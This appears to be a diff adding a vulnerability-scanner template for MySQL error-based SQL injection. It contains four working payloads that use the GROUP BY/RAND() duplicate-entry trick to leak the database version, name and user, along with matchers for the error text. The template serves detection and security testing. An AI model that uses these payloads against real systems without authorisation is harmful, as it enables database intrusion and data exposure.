@@ -1,0 +1,30 @@
+id: sqli-duplicate-entry-error
+
+info:
+  name: 'MySQL Error-Based Injection — Duplicate Entry / GROUP BY'
+  severity: 'critical'
+  description: |
+    MySQL GROUP BY + RAND() + COUNT(*) 조합으로 Duplicate entry 에러를
+    유발해 서브쿼리 결과를 에러 메시지에 노출하는 기법 탐지.
+
+definition:
+  method: ['GET', 'POST']
+  position: ['query', 'body', 'form_field']
+
+payloads:
+  - "1 AND (SELECT 1 FROM (SELECT COUNT(*),concat((SELECT version()),0x3a,floor(rand(0)*2))x FROM information_schema.tables GROUP BY x)a)--"
+  - "1 AND (SELECT 1 FROM (SELECT COUNT(*),concat((SELECT database()),0x3a,floor(rand(0)*2))x FROM information_schema.tables GROUP BY x)a)--"
+  - "1 AND (SELECT 1 FROM (SELECT COUNT(*),concat((SELECT user()),0x3a,floor(rand(0)*2))x FROM information_schema.tables GROUP BY x)a)--"
+  - "' AND (SELECT 1 FROM (SELECT COUNT(*),concat(database(),floor(rand(0)*2))x FROM information_schema.tables GROUP BY x)a) AND '1'='1"
+
+matchers-condition: or
+
+matchers:
+  - type: word
+    words:
+      - 'duplicate entry'
+
+  - type: regex
+    regex:
+      - "Duplicate entry '.*' for key"
+      - "Duplicate entry '.*[0-9]+\.[0-9]"    # 버전 정보 포함된 에러
